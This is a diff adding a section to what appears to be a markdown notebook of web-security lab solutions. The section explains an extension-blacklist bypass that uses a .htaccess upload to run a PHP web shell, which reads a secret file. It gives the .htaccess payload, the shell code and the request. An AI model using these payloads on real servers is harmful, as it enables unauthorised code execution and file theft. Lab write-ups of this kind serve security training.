@@ -309,6 +309,29 @@ GET /files/avatars/exploit.php
 
 ---
 
+### Web shell upload via extension blacklist bypass
+
+**Methodology:** `.php` is blacklisted, but the Apache server lets you upload a `.htaccess`. Upload a `.htaccess` that maps a custom extension (`.l33t`) to the PHP handler, then upload your shell as `exploit.l33t` and request it.
+
+**Payload(s):**
+
+First upload as `filename=".htaccess"` (Content-Type `text/plain`), body:
+```
+AddType application/x-httpd-php .l33t
+```
+
+Then upload the PHP shell as `filename="exploit.l33t"`:
+```
+<?php echo file_get_contents('/home/carlos/secret'); ?>
+```
+
+Then fetch:
+```
+GET /files/avatars/exploit.l33t
+```
+
+---
+
 ## Authentication vulnerabilities
 
 ### Password reset poisoning via middleware
